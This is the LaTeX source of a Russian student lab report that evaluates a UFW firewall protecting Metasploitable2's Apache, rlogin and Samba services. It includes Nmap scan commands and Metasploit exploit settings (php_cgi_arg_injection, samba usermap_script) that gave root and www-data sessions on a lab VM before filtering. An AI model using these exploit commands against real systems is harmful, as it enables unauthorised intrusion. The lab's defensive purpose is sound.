@@ -1,0 +1,186 @@
+\documentclass[14pt,a4paper]{extarticle}
+\usepackage{fontspec}
+\usepackage{polyglossia}
+\setmainlanguage{russian}
+\setmainfont{Times New Roman}
+\setmonofont{Courier New}
+\newfontfamily\cyrillicfonttt{Courier New}
+\usepackage{geometry}
+\geometry{left=30mm,right=15mm,top=20mm,bottom=20mm}
+\usepackage{graphicx}
+\usepackage{float}
+\usepackage{caption}
+\usepackage{array,booktabs,tabularx}
+\usepackage{setspace}
+\usepackage{indentfirst}
+\usepackage{listings}
+\lstset{basicstyle=\ttfamily\small,breaklines=true,columns=fullflexible,frame=single,keepspaces=true}
+\usepackage{hyperref}
+\hypersetup{hidelinks}
+\setstretch{1.2}
+\setlength{\emergencystretch}{3em}
+\setlength{\parindent}{1.25cm}
+\captionsetup{font=small,labelfont=bf}
+\newcommand{\shot}[2]{\begin{figure}[H]\centering\includegraphics[width=0.72\textwidth,height=0.55\textheight,keepaspectratio]{images/#1}\caption{#2}\end{figure}}
+\begin{document}
+\begin{titlepage}
+\begin{center}
+    \includegraphics[width=1cm]{images/image.png}\par
+МИНИСТЕРСТВО НАУКИ И ВЫСШЕГО ОБРАЗОВАНИЯ\par
+РОССИЙСКОЙ ФЕДЕРАЦИИ\par\vspace{0.6cm}
+Федеральное государственное автономное образовательное учреждение\par
+высшего образования\par
+{\bfseries «Дальневосточный федеральный университет» (ДВФУ)}\par
+\vspace{0.4cm}
+Институт математики и компьютерных технологий\par
+Департамент математического и компьютерного моделирования\par
+\vspace{2.2cm}
+{\Large\bfseries ЛАБОРАТОРНАЯ РАБОТА № 3}\par\vspace{0.5cm}
+{\large Оценка эффективности защиты сетевых сервисов ОС Metasploitable2\par с помощью межсетевого экрана}\par
+\vspace{2cm}
+\end{center}
+\begin{flushright}
+Студентка группы Б9123-02.03.01сцт\\
+Избосарова Жасмина Олимжоновна\\[0.6cm]
+Руководитель: З.А. Московченко
+\end{flushright}
+\vfill
+\begin{center}Владивосток\\2026\end{center}
+\end{titlepage}
+
+\clearpage
+\section*{Формулировка лабораторной работы}
+\addcontentsline{toc}{section}{Формулировка лабораторной работы}
+\textbf{Тема:} Оценка эффективности защиты сетевых сервисов ОС Metasploitable2 с помощью межсетевого экрана.
+
+\textbf{Цель:} Исследовать изменение доступности уязвимых сетевых сервисов ОС Metasploitable2 и возможности их эксплуатации после установки и настройки средства сетевой защиты.
+
+\textbf{Задачи:}
+\begin{enumerate}
+\item Восстановить виртуальную лабораторную среду, использованную в лабораторной работе № 2.
+\item Зафиксировать исходное состояние трёх уязвимых сетевых сервисов и результаты проверки возможности удалённого доступа.
+\item Выбрать и настроить средство межсетевого экранирования: UFW или iptables.
+\item Повторить сетевое сканирование и проверку тех же уязвимостей после включения защиты.
+\item Сравнить результаты до и после защиты и оформить отчёт.
+\end{enumerate}
+\clearpage
+\section{Цель и задачи лабораторной работы}
+Цель работы --- исследовать, как настройка межсетевого экрана меняет доступность уязвимых сетевых служб Metasploitable2 и возможность их удалённой эксплуатации из Kali Linux.
+
+Для достижения цели требовалось восстановить виртуальную среду, проверить доступность выбранных служб до настройки защиты, сохранить исходные правила фильтрации, настроить UFW, повторить сканирование и проверки через Metasploit, а затем сопоставить полученные результаты.
+
+\section{Лабораторная среда и выбранные сервисы}
+Виртуальная машина Kali Linux использовалась для проверки, Metasploitable2 --- как исследуемый узел. По выводу сетевой конфигурации адрес Metasploitable2 --- \texttt{192.168.122.60}, Kali Linux --- \texttt{192.168.122.220}. Связность между виртуальными машинами подтверждена ответами на ICMP-запросы. Исследование выполнялось в виртуальной лабораторной сети.
+
+Для сравнения выбраны Apache httpd (TCP/80), rlogin (TCP/513) и Samba (TCP/445). Первичное сканирование Nmap также обнаружило другие открытые службы, однако далее анализируются именно три указанных порта.
+
+\shot{img-001.png}{Сетевой адрес Metasploitable2, полученный командой ifconfig.}
+\shot{img-003.png}{Проверка адреса Kali Linux и доступности Metasploitable2 командой ping.}
+
+\section{Результаты до настройки защиты}
+Первичное сканирование Nmap обнаружило все три выбранных порта в состоянии \texttt{open}. Для TCP/80 была определена служба Apache httpd 2.2.8, для TCP/445 --- Samba smbd 3.X--4.X, для TCP/513 --- login (rlogin).
+
+\shot{img-004.png}{Первичное сканирование Metasploitable2 командой Nmap.}
+
+Проверка Apache через модуль Metasploit \path{exploit/multi/http/php_cgi_arg_injection} завершилась открытием Meterpreter-сеанса. Команда \texttt{whoami} в полученной оболочке показала пользователя \texttt{www-data}.
+
+\shot{img-005.png}{Успешная проверка Apache: открыт Meterpreter-сеанс.}
+
+При проверке rlogin была выполнена попытка входа под пользователем \texttt{msfadmin}. На скриншоте показан переход к командной строке Metasploitable2. Это подтверждает доступность удалённого входа в использованных условиях.
+
+\shot{img-006.png}{Проверка удалённого входа через rlogin.}
+
+Проверка Samba с модулем \path{exploit/multi/samba/usermap_script} завершилась открытием командного сеанса. В выведенной оболочке команда \texttt{whoami} показала пользователя \texttt{root}.
+
+\shot{img-007.png}{Успешная проверка Samba: открыт командный сеанс с правами root.}
+
+\section{Выбор и настройка межсетевого экрана}
+В качестве средства защиты выбрана UFW. Первичная проверка показала, что UFW не загружен. Перед настройкой исходные правила были сохранены в файл \path{iptables_backup.rules}. Затем разрешён входящий SSH-трафик на TCP/22 и запрещены подключения к TCP-портам 80, 513 и 445. После добавления правил UFW был включён, а его состояние проверено командой \path{sudo ufw status verbose}.
+
+Такое разрешение TCP/22 оставляет административный SSH-доступ, в то время как правила \texttt{deny} ограничивают выбранные для исследования службы.
+
+\shot{img-008.png}{Проверка исходного состояния UFW, сохранение правил и добавление фильтрации.}
+\shot{img-009.png}{Включённый UFW: TCP/22 разрешён, порты TCP/80, TCP/513 и TCP/445 запрещены.}
+
+\subsection*{Использованные команды}
+На снимках выполнения работы видны следующие команды. Адреса и параметры в них соответствуют лабораторной среде из отчёта.
+
+\begin{lstlisting}
+# Определение адреса Metasploitable2
+ifconfig
+
+# Проверка сетевых интерфейсов Kali и связи с целью
+ip a
+ping -c 4 192.168.122.60
+
+# Первичное сканирование и определение версий сервисов
+sudo nmap -sS -sV -O 192.168.122.60
+
+# Проверка исходного состояния UFW и резервное сохранение правил
+sudo ufw status verbose
+sudo iptables-save > ~/iptables_backup.rules
+
+# Правила UFW: сохранить SSH и закрыть исследуемые сервисы
+sudo ufw allow 22/tcp
+sudo ufw deny 80/tcp
+sudo ufw deny 513/tcp
+sudo ufw deny 445/tcp
+sudo ufw enable
+sudo ufw status verbose
+
+# Повторное сканирование тех же портов
+nmap -sV -p 22,80,445,513 192.168.122.60
+\end{lstlisting}
+
+Для проверок эксплуатации использовалась консоль Metasploit. Для HTTP и Samba на снимках указаны соответствующие модули и параметры цели; после настройки сетевого экрана повторные запуски не создали сеансов.
+
+\begin{lstlisting}
+# HTTP: проверка Apache до и после фильтрации
+use exploit/multi/http/php_cgi_arg_injection
+set RHOSTS 192.168.122.60
+set RPORT 80
+set LHOST 192.168.122.220
+exploit
+
+# Samba: проверка службы до и после фильтрации
+use exploit/multi/samba/usermap_script
+set RHOSTS 192.168.122.60
+set RPORT 445
+set LHOST 192.168.122.220
+exploit
+
+# Проверка удалённого входа rlogin
+rlogin -l msfadmin 192.168.122.60
+\end{lstlisting}
+
+\section{Повторное сканирование и проверка эксплуатации}
+После включения UFW повторное сканирование тех же портов показало для TCP/80, TCP/445 и TCP/513 состояние \texttt{filtered}. Это означает, что сканер не получил ответа, позволяющего установить доступность служб: соединения фильтруются межсетевым экраном. TCP/22 остался открытым, что соответствует настроенному разрешающему правилу.
+
+\shot{img-011.png}{Повторное сканирование после включения UFW: выбранные порты имеют состояние filtered.}
+
+Повторная проверка Apache не создала сеанс Metasploit. Попытка эксплуатации Samba также завершилась ошибкой недостижимости и тайм-аутом. Проверка rlogin на скриншоте завершилась сообщением о невозможности соединения.
+
+\shot{img-012.png}{Повторная проверка Apache: сеанс не создан.}
+\shot{rlogin_filtered.png}{Повторная проверка rlogin: соединение не установлено.}
+\shot{img-014.png}{Повторная проверка Samba: соединение недостижимо, сеанс не создан.}
+
+\section{Сравнение результатов}
+\begin{table}[H]
+\centering
+\footnotesize
+\setlength{\tabcolsep}{3pt}
+\begin{tabular}{|p{3.5cm}|>{\centering\arraybackslash}p{2.6cm}|>{\centering\arraybackslash}p{2.6cm}|>{\centering\arraybackslash}p{2.6cm}|>{\centering\arraybackslash}p{2.6cm}|}
+\hline
+\textbf{Сервис (порт)} & \textbf{До защиты: порт} & \textbf{До защиты: доступ} & \textbf{После защиты: порт} & \textbf{После защиты: доступ}\\ \hline
+Apache httpd (80/tcp) & open & Есть & filtered & Нет\\ \hline
+rlogin (513/tcp) & open & Есть & filtered & Нет\\ \hline
+Samba (445/tcp) & open & Есть & filtered & Нет\\ \hline
+\end{tabular}
+\caption{Сопоставление доступности выбранных сервисов до и после настройки UFW.}
+\end{table}
+
+\section{Вывод}
+В ходе работы были изучены три сетевые службы Metasploitable2 до и после применения правил UFW. До включения защиты порты TCP/80, TCP/513 и TCP/445 определялись как открытые. Проверки подтвердили возможность удалённого взаимодействия: для Apache и Samba были получены сеансы, для rlogin показан удалённый вход. После включения правил Nmap определял выбранные порты как \texttt{filtered}; повторные проверки не установили сеансов и не смогли подключиться к службам. При этом TCP/22 остался разрешённым для администрирования.
+
+Полученный результат показывает, что правила межсетевого экрана ограничили доступ к выбранным службам из проверяемой сети. Они не устраняют уязвимости в самих программах, поэтому фильтрацию следует сочетать с обновлением ПО и безопасной конфигурацией сервисов.
+\end{document}
